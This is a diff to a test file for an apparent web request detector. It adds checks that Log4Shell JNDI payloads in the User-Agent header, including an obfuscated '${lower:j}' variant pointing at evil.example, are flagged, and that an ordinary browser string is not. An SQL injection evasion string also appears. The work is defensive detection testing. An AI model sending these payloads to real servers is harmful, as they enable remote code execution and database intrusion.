@@ -82,6 +82,15 @@ test('evasion tricks are normalized away', () => {
   assert.ok(ids(req({ query: "1'/**/UNION/**/SELECT/**/1" })).includes('sqli-union'));
 });
 
+test('Log4Shell payloads in the User-Agent header are caught (the most common way they are sent)', () => {
+  assert.ok(ids(req({ ua: '${jndi:ldap://evil.example/a}' })).includes('jndi-injection'));
+  assert.ok(ids(req({ ua: '${${lower:j}ndi:ldap://evil.example/a}' })).includes('expr-lookup'));
+  assert.deepEqual(
+    ids(req({ ua: 'Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5) AppleWebKit/605.1.15 Safari/605.1.15' })),
+    [],
+  );
+});
+
 // Realistic benign traffic must not trip blocking rules (score >= 5) — false positives lock out real users.
 const BENIGN: Partial<Inspectable>[] = [
   { query: 'select\nid,title,created_at\norder\ncreated_at.desc\nlimit\n20' },
